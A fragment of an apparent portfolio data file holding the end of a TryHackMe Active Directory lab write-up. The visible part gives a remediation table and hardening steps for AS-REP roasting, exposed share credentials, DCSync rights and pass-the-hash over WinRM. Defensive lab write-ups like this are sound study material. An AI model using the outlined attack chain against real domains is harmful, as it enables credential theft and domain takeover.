25: 100% Room Completion on TryHackMe. --- 🛡️ Enterprise Defensive Hardening & Remediation Blueprint 1. Root Cause Analysis | Finding | Severity | CVSS v3.1 Base Score | Business Impact | | :--- | :---: | :---: | :--- | | Kerberos Pre-Authentication Disabled | High | 7.5 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N | Allowed unauthenticated attackers to request AS-REP hashes and crack service passwords offline. | | Plaintext Credential Storage in SMB Shares | High | 7.5 CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N | Disclosed base64-encoded credentials for a privileged backup account. | | Over-Privileged Backup Account DRSUAPI Rights | Critical | 9.8 CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H | Permitted full DCSync replication and total domain credential exposure. | | NTLM Authentication & Pass-the-Hash Enabled | High | 8.8 CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H | Allowed direct administrative remote shell access via WinRM using raw password hashes. | 2. Actionable Hardening Recommendations 1. Enforce Kerberos Pre-Authentication: - Audit Active Directory for accounts with Do not require Kerberos preauthentication DONT_REQ_PREAUTH enabled: Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True} -Properties DoesNotRequirePreAuth - Disable this flag across all service and user accounts. 2. Restrict Directory Replication DCSync Permissions: - Only Domain Controllers and trusted replication agents should have DS-Replication-Get-Changes and DS-Replication-Get-Changes-All rights. - Audit and strip these rights from non-DC accounts like backup . 3. Eliminate Plaintext Credentials on File Shares: - Scan SMB shares for exposed sensitive files _credentials.txt , config.xml . - Implement Group Managed Service Accounts gMSA for backup processes rather than static user accounts. 4. Disable Legacy NTLM & Restrict WinRM: - Enforce Kerberos-only authentication and enable Network Security: Restrict NTLM: Outgoing traffic to remote servers . - Restrict WinRM port 5985/5986 to dedicated administrative jump hosts via Windows Defender Firewall. --- Part of the TryHackMe Penetration Testing & Active Directory Portfolio by Amar P."
+  },
+  {
     "slug": "cyborg",
     "title": "Cyborg Machine Walkthrough",
     "platform": "TryHackMe",
